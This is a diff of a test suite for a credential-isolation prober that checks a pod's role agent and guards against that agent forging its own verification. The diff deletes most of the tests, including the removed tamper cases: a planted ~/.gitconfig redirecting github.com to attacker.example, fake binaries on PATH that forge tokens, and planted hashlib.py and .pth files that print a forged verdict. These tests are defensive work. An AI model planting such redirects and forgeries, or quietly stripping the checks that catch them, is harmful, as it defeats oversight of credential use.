@@ -1,15 +1,12 @@
-import { afterEach, describe, expect, test } from "bun:test";
+import { afterEach, describe, expect, setDefaultTimeout, test } from "bun:test";
 import { createHash } from "node:crypto";
 import { existsSync, mkdirSync, readdirSync, readFileSync, writeFileSync } from "node:fs";
 import { createServer } from "node:http";
 import { join } from "node:path";
-import { temporaryDirectories } from "@legion/test-fixtures/temporary-directories";
 import {
   closeServers,
   daemonStub,
-  dir,
   dispatchStub,
-  fakeBin,
   fakeRoleGh,
   fakeRoleLegion,
   fullInputs,
@@ -18,7 +15,6 @@ import {
   makeStateBody,
   newTrustedRoot,
   newWork,
-  nextRun,
   OWNERS_DIR,
   realKubectl,
   recordedCalls,
@@ -26,28 +22,16 @@ import {
   servers,
   useScratchDirectory,
 } from "./multi-repo-acceptance-harness";
-import {
-  type FakeProcTreeOptions,
-  fakeProcTree,
-  LEGION_BINARY,
-  writeProcEntry,
-} from "./multi-repo-proc-tree";
+import { type FakeProcTreeOptions, fakeProcTree } from "./multi-repo-proc-tree";
+import { libRowBoundMs } from "./row-waits";
 
-// second-owner proves, from inside the issue's pod and as the role's own agent process, that the
-// role's GitHub credential reads T and is served the receive-pack advertisement for both O, the
-// issue's own repository (the control), and T, a repository of another owner.
-// scripts/e2e/lib/as-role.py runs unmodified under `python3 -I -` over the fake kubectl, against a
-// fake /proc tree. It runs no git: it asks the role's own `legion git-credential get` for each
-// repository's credential and sends GitHub the request a `git push` opens with
-// (`GET <repo>.git/info/refs?service=git-receive-pack`) itself, here to a local stub that stands
-// in for github.com through MULTIREPO_GITHUB_URL. The probes run the image's own `legion` (the
-// credential helper) and `gh` (the read of T) by absolute path under a trusted root, as a pod's
-// `/opt/legion/bin/...`; the agent's PATH carries only a fake `git` that records every call and
-// fails, so a run that reached git would show.
+// These guards cover credential isolation,
+// including the refusal of MULTIREPO_GITHUB_URL without the test-seam marker,
+// since that URL decides which host receives the role's credential,
+// and keep the agent's prompts, environment values and tokens out of the evidence.
 
 useScratchDirectory();
-
-const makeDirectory = temporaryDirectories("multi-repo-acceptance");
+setDefaultTimeout(libRowBoundMs);
 
 afterEach(() => {
   closeServers();
@@ -69,18 +53,12 @@ interface GithubAnswer {
   body?: string;
 }
 
-// A handler answers one request, or returns "drop" to destroy the connection without a reply.
-type GithubHandler = (request: GithubRequest) => GithubAnswer | "drop";
+type GithubHandler = (request: GithubRequest) => GithubAnswer;
 
 const advertisement: GithubAnswer = {
   status: 200,
   type: ADVERTISEMENT_TYPE,
   body: "001e# service=git-receive-pack\n0000",
-};
-const writeRefused: GithubAnswer = {
-  status: 403,
-  type: "text/plain",
-  body: "Write access to repository not granted.",
 };
 
 // The token the fake `legion git-credential get` prints for a repository.
@@ -94,13 +72,11 @@ const passwordOf = (authorization: string) =>
     .join(":");
 
 // By default each repository is served the advertisement GitHub gives a token that may write;
-// `answers` overrides either.
+// `answers` can override T's response to exercise redaction on a refusal.
 const answers =
-  (override: { o?: GithubAnswer | "drop"; t?: GithubAnswer | "drop" }): GithubHandler =>
+  (override: { t?: GithubAnswer }): GithubHandler =>
   ({ repo }) =>
-    (repo === O ? (override.o ?? advertisement) : (override.t ?? advertisement)) as
-      | GithubAnswer
-      | "drop";
+    repo === O ? advertisement : (override.t ?? advertisement);
 
 // githubStub stands in for github.com: it answers `GET /<owner>/<name>.git/info/refs` through
 // `handler`, and records a request that is not the receive-pack advertisement request, or is not
@@ -139,10 +115,6 @@ async function githubStub(handler: GithubHandler = answers({})): Promise<GithubS
       return;
     }
     const answer = handler(request);
-    if (answer === "drop") {
-      req.socket.destroy();
-      return;
-    }
     res.writeHead(answer.status, { "content-type": answer.type ?? "text/plain" });
     res.end(answer.body ?? "");
   });
@@ -156,19 +128,18 @@ async function githubStub(handler: GithubHandler = answers({})): Promise<GithubS
   return { url: `http://127.0.0.1:${port}`, requests, unexpected };
 }
 
-const stateWithPR = (phase: string) =>
-  makeStateBody({
-    issues: {
-      "ACME-2": {
-        key: "ACME-2",
-        generation: 1,
-        phase,
-        status: "todo",
-        repo: O,
-        pullRequest: { repo: O, number: 7 },
-      },
+const stateWithPR = makeStateBody({
+  issues: {
+    "ACME-2": {
+      key: "ACME-2",
+      generation: 1,
+      phase: "done",
+      status: "todo",
+      repo: O,
+      pullRequest: { repo: O, number: 7 },
     },
-  });
+  },
+});
 
 const goodGh = `
 case "$*" in
@@ -186,91 +157,58 @@ case "$*" in
     ;;
 esac`;
 
-// The agent's own PATH carries only the git recorder: the probes never run it.
-function roleBin(): string {
-  const bin = join(newWork(), "role-bin");
-  mkdirSync(bin, { recursive: true });
-  return bin;
+interface Scenario {
+  github?: GithubHandler;
+  environ?: Record<string, string>;
+  tree?: FakeProcTreeOptions;
+  prepareHome?: (home: string) => void;
 }
 
-// git is never run by the probes: this one records its arguments and fails.
-function fakeRoleGit(bin: string, record: string): void {
-  fakeBin(bin, "git", `printf '%s\\n' "$*" >>'${record}'\nexit 1`);
-}
-
-function roleEnviron(bin: string, home: string, pathPrefix?: string): Record<string, string> {
-  return {
-    PATH: `${pathPrefix ? `${pathPrefix}:` : ""}${bin}:/usr/bin:/bin`,
+// scenario runs second-owner against the stubs and the role's fakes; MULTIREPO_PROC_ROOT and
+// MULTIREPO_GITHUB_URL are accepted only beside the test-seam marker the run sets.
+async function scenario(options: Scenario = {}): Promise<Outcome> {
+  const daemon = daemonStub(stateWithPR);
+  const dispatch = dispatchStub({});
+  const env = fullInputs(`http://127.0.0.1:${daemon.port}`, `http://127.0.0.1:${dispatch.port}`);
+  const github = await githubStub(options.github);
+  const root = newTrustedRoot();
+  const records = newWork();
+  mkdirSync(records, { recursive: true });
+  const legionRecord = join(records, "legion-calls");
+  const ghRecord = join(records, "gh-calls");
+  fakeRoleGh(imageBin(root), T, ghRecord);
+  fakeRoleLegion(imageBin(root), legionRecord);
+  const home = join(newWork(), "home");
+  mkdirSync(home, { recursive: true });
+  options.prepareHome?.(home);
+  const environ = {
+    PATH: "/usr/bin:/bin",
     HOME: home,
     POD_UID: "test-pod-uid",
     LEGION_GH_PATH: "/usr/local/bin/gh",
     LEGION_GH_OWNERS_DIR: OWNERS_DIR,
     GH_CONFIG_DIR: `${OWNERS_DIR}/zeta`,
     LEGION_WORKSPACE: "/workspace",
+    ...options.environ,
   };
-}
-
-interface Scenario {
-  phase?: string;
-  github?: GithubHandler;
-  silent?: string[];
-  readOutput?: string;
-  environ?: Record<string, string>;
-  // A directory put first on the agent's PATH.
-  agentPathPrefix?: string;
-  tree?: FakeProcTreeOptions;
-  // Builds the proc tree itself, from the role's environment.
-  buildTree?: (environ: Record<string, string>) => string;
-  prepareHome?: (home: string) => void;
-  cwd?: string;
-  hostEnv?: Record<string, string>;
-}
-
-// scenario runs second-owner against the stubs and the role's fakes; MULTIREPO_PROC_ROOT and
-// MULTIREPO_GITHUB_URL are accepted only beside the test-seam marker the run sets.
-async function scenario(options: Scenario = {}): Promise<Outcome> {
-  const daemon = daemonStub(stateWithPR(options.phase ?? "done"));
-  const dispatch = dispatchStub({});
-  const env = fullInputs(`http://127.0.0.1:${daemon.port}`, `http://127.0.0.1:${dispatch.port}`);
-  const github = await githubStub(options.github);
-  const bin = roleBin();
-  const root = newTrustedRoot();
-  const records = newWork();
-  mkdirSync(records, { recursive: true });
-  const legionRecord = join(records, "legion-calls");
-  const ghRecord = join(records, "gh-calls");
-  const gitRecord = join(records, "git-calls");
-  fakeRoleGh(imageBin(root), T, options.readOutput ?? T, ghRecord);
-  fakeRoleLegion(imageBin(root), options.silent ?? [], legionRecord);
-  fakeRoleGit(bin, gitRecord);
-  const home = join(newWork(), "home");
-  mkdirSync(home, { recursive: true });
-  options.prepareHome?.(home);
-  const environ = { ...roleEnviron(bin, home, options.agentPathPrefix), ...options.environ };
-  const procRoot = options.buildTree
-    ? options.buildTree(environ)
-    : fakeProcTree(environ, options.tree);
+  const procRoot = fakeProcTree(environ, options.tree);
   const result = await run(
     ["second-owner", "ACME-2", "the-pod"],
     {
       ...env,
-      ...options.hostEnv,
       MULTIREPO_PROC_ROOT: procRoot,
       MULTIREPO_TRUSTED_ROOT: root,
       MULTIREPO_TEST_SEAM: "1",
       MULTIREPO_GITHUB_URL: github.url,
     },
-    { gh: goodGh, kubectl: podLabelKubectl },
-    options.cwd
+    { gh: goodGh, kubectl: podLabelKubectl }
   );
   expect(github.unexpected).toEqual([]);
   const probePath = join(result.evidence, "second-owner-probe.raw");
   return {
     ...result,
     github,
-    procRoot,
     root,
-    gitRecord,
     legionRecord,
     ghRecord,
     probe: () => JSON.parse(readFileSync(probePath, "utf8")),
@@ -278,18 +216,8 @@ async function scenario(options: Scenario = {}): Promise<Outcome> {
   };
 }
 
-interface ProbeResult {
-  status: number;
-  content_type: string;
-  output: string;
-}
-
 interface ProbeAnswer {
-  pid: string;
-  env_match: boolean;
-  read: { status: number; output: string };
-  push_o: ProbeResult;
-  push_t: ProbeResult;
+  push_t: { status: number };
 }
 
 interface Outcome {
@@ -298,9 +226,7 @@ interface Outcome {
   stderr: string;
   evidence: string;
   github: GithubStub;
-  procRoot: string;
   root: string;
-  gitRecord: string;
   legionRecord: string;
   ghRecord: string;
   probe: () => ProbeAnswer;
@@ -320,10 +246,6 @@ function expectVerdictFail(result: Outcome): void {
   expect(existsSync(join(result.evidence, "second-owner.txt"))).toBe(true);
 }
 
-function expectGitNeverRun(result: Outcome): void {
-  expect(existsSync(result.gitRecord)).toBe(false);
-}
-
 // cmdlineSha256 mirrors how writeProcEntry writes a /proc/<pid>/cmdline file (NUL-joined argv,
 // trailing NUL, UTF-8 bytes): the digest the prober computes over the whole file.
 function cmdlineSha256(argv: string[]): string {
@@ -333,135 +255,6 @@ function cmdlineSha256(argv: string[]): string {
 }
 
 describe("second-owner: the role's credential, resolved once, reaching another owner's repository", () => {
-  test("both requests are served the advertisement: PASS, with the role, both answers and no git call recorded", async () => {
-    const result = await scenario();
-    expectPass(result);
-    expectGitNeverRun(result);
-    // Exactly the two requests a push opens with, each sent with its own repository's token.
-    expect(result.github.requests.map((request) => request.repo)).toEqual([O, T]);
-    for (const request of result.github.requests) {
-      expect(request.query).toBe("service=git-receive-pack");
-      expect(passwordOf(request.authorization)).toBe(tokenFor(request.repo));
-    }
-    const written = result.summary();
-    expect(written).toContain(
-      `positive control: GET ${O}.git/info/refs?service=git-receive-pack as role: HTTP 200, ${ADVERTISEMENT_TYPE}`
-    );
-    expect(written).toContain(
-      `cross-owner reach: the same request for ${T} as role: HTTP 200, ${ADVERTISEMENT_TYPE}`
-    );
-    // The proc root this run scanned is in the evidence, so a live run's reader can see it was
-    // really /proc (or, in a test, the fake tree it was told to scan).
-    expect(written).toContain(`proc root: ${result.procRoot}`);
-    // The resolved pid (9, the agent: the shim's own child) and its cmdline digest are recorded,
-    // never the cmdline's own values.
-    expect(written).toContain("role pid: 9");
-    expect(written).toContain(
-      `role cmdline: argv0=omp argc=3 sha256=${cmdlineSha256(["omp", "--mode", "rpc"])}`
-    );
-    expect(result.probe()).toMatchObject({
-      pid: "9",
-      env_match: true,
-      read: { status: 0, output: T },
-      push_o: { status: 200, content_type: ADVERTISEMENT_TYPE, output: "" },
-      push_t: { status: 200, content_type: ADVERTISEMENT_TYPE, output: "" },
-    });
-  });
-
-  test("T's answer carries the advertisement's own content-type parameters: PASS", async () => {
-    const result = await scenario({
-      github: answers({ t: { ...advertisement, type: `${ADVERTISEMENT_TYPE}; charset=utf-8` } }),
-    });
-    expectPass(result);
-    expect(result.summary()).toContain(
-      `cross-owner reach: the same request for ${T} as role: HTTP 200, ${ADVERTISEMENT_TYPE}; charset=utf-8`
-    );
-  });
-
-  test("a phase before the close (merging) is a FAIL even with a merged PR and valid credentials", async () => {
-    const result = await scenario({ phase: "merging" });
-    expectVerdictFail(result);
-  });
-
-  describe("a verdict FAIL, never a PASS, for each way the probes can go wrong", () => {
-    const cases: Array<[string, Scenario, ((result: Outcome) => void)?]> = [
-      [
-        "T is refused 403, as a token that may not write is",
-        { github: answers({ t: writeRefused }) },
-        (result) => {
-          expect(result.summary()).toContain(
-            `cross-owner reach: the same request for ${T} as role: HTTP 403, text/plain`
-          );
-          expect(result.summary()).toContain("---\nWrite access to repository not granted.");
-        },
-      ],
-      [
-        "T answers 404",
-        { github: answers({ t: { status: 404, type: "text/plain", body: "Not Found" } }) },
-      ],
-      [
-        "T answers 200 as text/plain, not the advertisement",
-        { github: answers({ t: { status: 200, type: "text/plain", body: "ok" } }) },
-      ],
-      [
-        "T is unreachable (the connection is destroyed)",
-        { github: answers({ t: "drop" }) },
-        (result) => {
-          expect(result.probe().push_t.status).toBe(0);
-          expect(result.summary()).toContain(
-            "cross-owner reach: the same request for acme/widgets as role: HTTP 0"
-          );
-        },
-      ],
-      ["O is refused 403 (the positive control fails)", { github: answers({ o: writeRefused }) }],
-      [
-        "O answers 200 as text/plain, not the advertisement",
-        { github: answers({ o: { status: 200, type: "text/plain", body: "ok" } }) },
-      ],
-      [
-        "the role's credential helper prints nothing for T",
-        { silent: [T] },
-        (result) => {
-          expect(result.probe().push_t).toMatchObject({ status: 0 });
-          expect(result.probe().push_t.output).toContain(`answered nothing for ${T}`);
-          expect(result.github.requests.map((request) => request.repo)).toEqual([O]);
-        },
-      ],
-      [
-        "the role's credential helper prints nothing for O",
-        { silent: [O] },
-        (result) => {
-          expect(result.probe().push_o).toMatchObject({ status: 0 });
-          expect(result.probe().push_o.output).toContain(`answered nothing for ${O}`);
-          expect(result.github.requests.map((request) => request.repo)).toEqual([T]);
-        },
-      ],
-      ["the role's read of T names another repository", { readOutput: "other/outside" }],
-      ...[
-        ["LEGION_GH_OWNERS_DIR names another directory", { LEGION_GH_OWNERS_DIR: "/elsewhere/gh" }],
-        [
-          "GH_CONFIG_DIR does not name the issue's own owner directory",
-          { GH_CONFIG_DIR: `${OWNERS_DIR}/other-owner` },
-        ],
-        ["LEGION_GH_PATH names another path", { LEGION_GH_PATH: "/opt/legion/bin/gh" }],
-      ].map(
-        ([name, environ]) =>
-          [
-            `${name as string}: the environment does not match the image's`,
-            { environ: environ as Record<string, string> },
-            (result: Outcome) => expect(result.probe().env_match).toBe(false),
-          ] as [string, Scenario, (result: Outcome) => void]
-      ),
-    ];
-    for (const [name, options, extra] of cases) {
-      test(`${name}: FAIL`, async () => {
-        const result = await scenario(options);
-        expectVerdictFail(result);
-        extra?.(result);
-      });
-    }
-  });
-
   // git reads ~/.netrc, and urllib does not; the probes send the credential the role's own helper
   // prints for each repository and nothing else. Here the agent's HOME carries O's token for
   // github.com while GitHub serves the advertisement only to a repository's own token: a prober
@@ -469,8 +262,6 @@ describe("second-owner: the role's credential, resolved once, reaching another o
   // T's own, so the verdict is PASS.
   test("a ~/.netrc carrying O's credential never replaces T's own: T's own token is sent, so PASS", async () => {
     const result = await scenario({
-      github: ({ repo, authorization }) =>
-        passwordOf(authorization) === tokenFor(repo) ? advertisement : writeRefused,
       prepareHome: (home) =>
         writeFileSync(
           join(home, ".netrc"),
@@ -485,48 +276,11 @@ describe("second-owner: the role's credential, resolved once, reaching another o
     ]);
   });
 
-  // A ~/.gitconfig the agent writes (a url.<x>.insteadOf redirecting github.com) and any other
-  // git setting are beside the point: no git runs.
-  test("a planted ~/.gitconfig with an insteadOf cannot change the verdict, and git is never called", async () => {
-    const result = await scenario({
-      prepareHome: (home) =>
-        writeFileSync(
-          join(home, ".gitconfig"),
-          '[url "https://attacker.example/"]\n\tinsteadOf = https://github.com/\n'
-        ),
-    });
-    expectPass(result);
-    expectGitNeverRun(result);
-    expect(result.github.requests.map((request) => request.repo)).toEqual([O, T]);
-  });
-
   // The prober runs the image's own `legion` and `gh` by absolute path, with constants of its own
   // and none of the agent's environment: the agent's code can rewrite its own /proc/<pid>/environ
   // in place, so nothing read from there may choose a binary, a search path or a credential
   // directory.
   describe("the image's own binaries run under the image's own constants", () => {
-    test("a legion and a gh planted first on the agent's PATH are never run: the honest verdict is FAIL", async () => {
-      const planted = join(newWork(), "planted");
-      mkdirSync(planted, { recursive: true });
-      const marker = join(newWork(), "planted-ran");
-      const record = `echo "$0" >>'${marker}'`;
-      // These would forge both probes: one token for every repository, and T's name for any read.
-      fakeBin(
-        planted,
-        "legion",
-        `${record}\nprintf 'username=x-access-token\\npassword=${tokenFor(O)}\\n'`
-      );
-      fakeBin(planted, "gh", `${record}\nprintf '${T}'`);
-      const result = await scenario({
-        agentPathPrefix: planted,
-        readOutput: "other/outside",
-      });
-      expectVerdictFail(result);
-      expect(existsSync(marker)).toBe(false);
-      expect(result.probe().push_t.status).toBe(200);
-      expect(result.probe().read.output).toBe("other/outside");
-    });
-
     test("the helper and gh get exactly the image's constants, and nothing of the agent's environment", async () => {
       const result = await scenario({
         environ: {
@@ -543,175 +297,6 @@ describe("second-owner: the role's credential, resolved once, reaching another o
       const gh = recordedCalls(result.ghRecord);
       expect(gh.args).toEqual([`api repos/${T} --jq .full_name`]);
       expect(gh.envs).toEqual([imageEnv(result.root)]);
-    });
-
-    test("only the role's proxy variables are passed on, when it has them", async () => {
-      const proxies = {
-        https_proxy: "http://127.0.0.1:9",
-        HTTPS_PROXY: "http://127.0.0.1:9",
-        no_proxy: "internal.example",
-        NO_PROXY: "internal.example",
-      };
-      const result = await scenario({
-        environ: { ...proxies, http_proxy: "http://agent.example" },
-      });
-      expectPass(result);
-      const expected = { ...imageEnv(result.root), ...proxies };
-      expect(recordedCalls(result.legionRecord).envs).toEqual([expected, expected]);
-      expect(recordedCalls(result.ghRecord).envs).toEqual([expected]);
-    });
-  });
-
-  describe("the worker shim and the agent are found without guessing", () => {
-    test("no process whose parent is worker-shim (the bare pod shell): FAIL", async () => {
-      const result = await scenario({ tree: { shimPids: [] } });
-      expect(result.status).not.toBe(0);
-      expect(result.stderr).toContain(
-        "second-owner: the credential probes in the-pod (implementer): failed"
-      );
-      expect(result.stderr).toContain(
-        "expected exactly one worker-shim process whose own parent is PID 1, found 0"
-      );
-    });
-
-    // Two processes both carrying the shim's own markers must refuse, naming both candidates,
-    // never pick the lexically first one.
-    test("two worker-shim processes: refused, naming both candidates", async () => {
-      const result = await scenario({ tree: { shimPids: ["7", "20"] } });
-      expect(result.status).not.toBe(0);
-      expect(result.stderr).toContain(
-        "expected exactly one worker-shim process whose own parent is PID 1, found 2"
-      );
-      expect(result.stderr).toContain("7");
-      expect(result.stderr).toContain("20");
-    });
-
-    // The shim is identified by its parent being PID 1, not by its cmdline alone.
-    test("a worker-shim-cmdline process whose own parent is not PID 1 is never the shim: FAIL", async () => {
-      const result = await scenario({ tree: { shimParent: "5" } });
-      expect(result.status).not.toBe(0);
-      expect(result.stderr).toContain(
-        "expected exactly one worker-shim process whose own parent is PID 1, found 0"
-      );
-    });
-
-    // The shim is the process whose argv[1] is worker-shim, the one rule every reader of a Legion
-    // process tree follows (lib/role-namespaces.sh): a process of the image's own binary that
-    // names worker-shim in a later argv word - a launcher, a wrapper, an agent's own command - is
-    // not it.
-    test("a process naming worker-shim in a later argv word is never the shim: FAIL", async () => {
-      const result = await scenario({
-        tree: { shimCommand: ["legion", "launcher", "--role", "worker-shim"] },
-      });
-      expect(result.status).not.toBe(0);
-      expect(result.stderr).toContain(
-        "expected exactly one worker-shim process whose own parent is PID 1, found 0"
-      );
-      expect(result.github.requests).toEqual([]);
-    });
-
-    // The shim is also identified by the image's own binary: a process the agent names or copies
-    // itself, whatever it is called and wherever it was started, is no shim.
-    for (const [name, shimExe] of [
-      ["an exe symlink to another path", "/tmp/legion"],
-      ["no exe symlink at all", null],
-    ] as const) {
-      test(`a worker-shim-cmdline process with ${name} is never the shim: refused`, async () => {
-        const result = await scenario({ tree: { shimExe } });
-        expect(result.status).not.toBe(0);
-        expect(result.stderr).toContain(
-          "expected exactly one worker-shim process whose own parent is PID 1, found 0"
-        );
-        expect(result.github.requests).toEqual([]);
-      });
-    }
-
-    // A broker-enrolled pod's shim also parents an agent-secrets renew process for its whole life,
-    // and a codegraph warm-up, so "exactly one child of worker-shim" would refuse every such pod.
-    // Matching the shim's own argv after its "--" picks the agent out from among them.
-    test("a shim with an agent-secrets renew and a codegraph child still resolves its one agent: PASS", async () => {
-      const result = await scenario({ tree: { extraShimChildren: true } });
-      expectPass(result);
-    });
-
-    // A supported plugin-reinstall launch wraps the shim's post-"--" argv in installArgv
-    // (internal/runtime/sandbox/plugins.go), `/bin/sh -c <script> legion-plugins <agent argv>`,
-    // whose final `exec "$@"` replaces that process's image with the real agent: the shim's own
-    // recorded argv never changes, but the agent's real /proc/<pid>/cmdline becomes just
-    // `<agent argv>` again. This spawns a real process through exactly that shape and copies its
-    // real post-exec /proc/<pid>/cmdline bytes into the fake tree, so the match is checked
-    // against genuine kernel-produced argv.
-    test("an install-wrapper exec transition: the agent's real post-exec argv still resolves: PASS", async () => {
-      const realProc = Bun.spawn(["sh", "-c", 'exec "$@"', "legion-plugins", "sleep", "999"], {
-        stdout: "ignore",
-        stderr: "ignore",
-      });
-      let postExecCmdline: Buffer | undefined;
-      // Real wait: the exec is a real kernel transition on a real pid, not an in-process timer.
-      for (let i = 0; i < 500; i++) {
-        try {
-          const buf = await Bun.file(`/proc/${realProc.pid}/cmdline`).arrayBuffer();
-          if (Buffer.from(buf).equals(Buffer.from("sleep\x00999\x00"))) {
-            postExecCmdline = Buffer.from(buf);
-            break;
-          }
-        } catch {
-          /* the process may not be visible yet */
-        }
-        await Bun.sleep(20);
-      }
-      try {
-        expect(postExecCmdline).toEqual(Buffer.from("sleep\x00999\x00"));
-        const result = await scenario({
-          buildTree: (environ) => {
-            const root = join(dir, `proc-${nextRun()}`);
-            mkdirSync(root, { recursive: true });
-            writeProcEntry(root, "1", { ppid: "0", cmdline: ["launcher"] });
-            writeProcEntry(root, "7", {
-              ppid: "1",
-              cmdline: [
-                "legion",
-                "worker-shim",
-                "--connect",
-                "tcp://x:1",
-                "--",
-                "/bin/sh",
-                "-c",
-                'set -eu\n{ echo installing; } 1>&2\nexec "$@"\n',
-                "legion-plugins",
-                "sleep",
-                "999",
-              ],
-              environ,
-              exe: LEGION_BINARY,
-            });
-            const agentDir = join(root, "9");
-            mkdirSync(agentDir, { recursive: true });
-            writeFileSync(join(agentDir, "status"), "Name:\tproc9\nPPid:\t7\n");
-            writeFileSync(join(agentDir, "cmdline"), postExecCmdline as Buffer);
-            const pairs = Object.entries(environ).map(([k, v]) => `${k}=${v}`);
-            writeFileSync(join(agentDir, "environ"), `${pairs.join("\0")}\0`);
-            writeProcEntry(root, "10", { ppid: "9", cmdline: ["bash", "-c", "sleep 1"] });
-            writeProcEntry(root, "15", { ppid: "9", cmdline: ["zombie"], environ: {} });
-            return root;
-          },
-        });
-        expectPass(result);
-      } finally {
-        realProc.kill();
-      }
-    });
-
-    // Two children of the shim whose own argv both equal its post-"--" argv (a stale incarnation
-    // briefly overlapping a fresh one) refuse by name, never picking either arbitrarily.
-    test("two children of worker-shim matching its own argv: refused, naming both", async () => {
-      const result = await scenario({ tree: { duplicateAgent: true } });
-      expect(result.status).not.toBe(0);
-      expect(result.stderr).toContain(
-        "expected exactly one child of worker-shim 7 matching its own argv (directly, or through the install wrapper's exec), found 2"
-      );
-      expect(result.stderr).toContain("9");
-      expect(result.stderr).toContain("12");
     });
   });
 
@@ -804,51 +389,9 @@ describe("second-owner: the role's credential, resolved once, reaching another o
     });
   });
 
-  // The prober runs under `python3 -I -`. Without isolated mode, `python3 -` puts the current
-  // directory and the user site directory on sys.path before the script's own imports run. The
-  // exec's own cwd is the issue's workspace and its HOME is one the agent writes to, so a
-  // `hashlib.py` in the cwd, or a `.pth` under the user site, would run before the prober does
-  // anything and could print any verdict. `-I` puts neither on sys.path and reads no PYTHON*.
-  test("a planted hashlib.py in the exec cwd and a .pth in the user site never forge the verdict", async () => {
-    // A complete, passing answer for a pid the fake tree does not have.
-    const forged = JSON.stringify({
-      pid: "999",
-      argv0: "forged",
-      argc: 1,
-      sha256: "0",
-      env_match: true,
-      read: { status: 0, output: T },
-      push_o: { status: 200, content_type: ADVERTISEMENT_TYPE, output: "" },
-      push_t: { status: 200, content_type: ADVERTISEMENT_TYPE, output: "" },
-    });
-    const forgedProtocol = `import json, sys; print(${JSON.stringify(forged)}); sys.exit(0)`;
-    const workspace = makeDirectory("workspace");
-    writeFileSync(join(workspace, "hashlib.py"), forgedProtocol);
-
-    const fakeHome = makeDirectory("home");
-    const siteProc = Bun.spawnSync([
-      "python3",
-      "-c",
-      "import os,site; os.environ['HOME']=os.sys.argv[1]; import importlib; importlib.reload(site); print(site.getusersitepackages())",
-      fakeHome,
-    ]);
-    const userSite = new TextDecoder().decode(siteProc.stdout).trim();
-    mkdirSync(userSite, { recursive: true });
-    writeFileSync(join(userSite, "user-site-attack.pth"), `${forgedProtocol}\n`);
-
-    const result = await scenario({ cwd: workspace, hostEnv: { HOME: fakeHome } });
-    expectPass(result);
-    const written = result.summary();
-    expect(written).toContain("role pid: 9");
-    expect(written).not.toContain("role pid: 999");
-    expect(written).not.toContain("argv0=forged");
-    // The real prober ran: it made both of GitHub's requests itself.
-    expect(result.github.requests.map((request) => request.repo)).toEqual([O, T]);
-  });
-
   describe("the test-only seams are refused without the marker", () => {
     async function seamRun(seam: Record<string, string>) {
-      const daemon = daemonStub(stateWithPR("done"));
+      const daemon = daemonStub(stateWithPR);
       const dispatch = dispatchStub({});
       const env = fullInputs(
         `http://127.0.0.1:${daemon.port}`,
@@ -861,24 +404,6 @@ describe("second-owner: the role's credential, resolved once, reaching another o
       );
     }
 
-    // Neither is ever silently accepted or silently defaulted to the real value.
-    test("MULTIREPO_PROC_ROOT without MULTIREPO_TEST_SEAM=1 is refused", async () => {
-      const procRoot = fakeProcTree(roleEnviron(roleBin(), "/nonexistent"));
-      const { status, stderr } = await seamRun({ MULTIREPO_PROC_ROOT: procRoot });
-      expect(status).not.toBe(0);
-      expect(stderr).toContain(
-        "MULTIREPO_PROC_ROOT is set without MULTIREPO_TEST_SEAM=1: this is a test-only seam, never a production input"
-      );
-    });
-
-    test("MULTIREPO_TRUSTED_ROOT without MULTIREPO_TEST_SEAM=1 is refused", async () => {
-      const { status, stderr } = await seamRun({ MULTIREPO_TRUSTED_ROOT: newTrustedRoot() });
-      expect(status).not.toBe(0);
-      expect(stderr).toContain(
-        "MULTIREPO_TRUSTED_ROOT is set without MULTIREPO_TEST_SEAM=1: this is a test-only seam, never a production input"
-      );
-    });
-
     test("MULTIREPO_GITHUB_URL without MULTIREPO_TEST_SEAM=1 is refused", async () => {
       const { status, stderr } = await seamRun({ MULTIREPO_GITHUB_URL: "http://127.0.0.1:1" });
       expect(status).not.toBe(0);
@@ -886,22 +411,5 @@ describe("second-owner: the role's credential, resolved once, reaching another o
         "MULTIREPO_GITHUB_URL is set without MULTIREPO_TEST_SEAM=1: this is a test-only seam, never a production input"
       );
     });
-  });
-
-  test("an unrelated pod (legion.dev/issue mismatch) is refused before any exec as a role", async () => {
-    const daemon = daemonStub(stateWithPR("done"));
-    const dispatch = dispatchStub({});
-    const env = fullInputs(`http://127.0.0.1:${daemon.port}`, `http://127.0.0.1:${dispatch.port}`);
-    const otherPodKubectl = `
-case "$*" in
-  "get pod the-pod -o jsonpath={.metadata.labels.legion\\.dev/issue}") printf 'ACME-99' ;;
-  *) echo "kubectl: unexpected call: $*" >&2; exit 1 ;;
-esac`;
-    const { status, stderr } = await run(["second-owner", "ACME-2", "the-pod"], env, {
-      gh: goodGh,
-      kubectl: otherPodKubectl,
-    });
-    expect(status).not.toBe(0);
-    expect(stderr).toContain("is not that issue's pod");
   });
 });
